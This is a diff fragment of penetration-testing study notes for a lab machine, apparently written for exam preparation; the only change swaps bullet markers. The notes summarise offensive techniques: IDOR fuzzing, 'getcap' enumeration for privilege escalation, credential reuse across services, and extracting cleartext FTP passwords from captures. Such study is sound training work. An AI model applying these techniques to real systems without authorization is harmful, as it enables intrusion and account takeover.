-|Password Attacks (Credential Reuse)|FTP creds → SSH reuse; always test recovered creds across all services|
-|Network Traffic Analysis|Wireshark TCP stream follow to extract plaintext FTP credentials from PCAP|
-### Techniques from this machine to remember for the exam
-
-- **IDOR pattern recognition:** Any URL with a numeric or sequential ID and no per-request ownership check is an IDOR candidate. Always fuzz from 0.
-- **`getcap -r / 2>/dev/null`** in the local enumeration checklist — not optional, and output should be read carefully. `cap_setuid`, `cap_dac_override`, and `cap_chown` are all instant escalation paths.
-- **Credential reuse discipline:** Never stop at one service. Recover creds → test FTP, SSH, HTTP login, SMB, anything exposed.
-- **FTP = plaintext:** In network capture analysis, filter FTP first. `USER`/`PASS` commands are always in cleartext.
+* **IDOR pattern recognition:** Any URL with a numeric or sequential ID and no per-request ownership check is an IDOR candidate. Always fuzz from 0.
+* **`getcap -r / 2>/dev/null`** in the local enumeration checklist — not optional, and output should be read carefully. `cap_setuid`, `cap_dac_override`, and `cap_chown` are all instant escalation paths.
+* **Credential reuse discipline:** Never stop at one service. Recover creds → test FTP, SSH, HTTP login, SMB, anything exposed.
+* **FTP = plaintext:** In network capture analysis, filter FTP first. `USER`/`PASS` commands are always in cleartext.
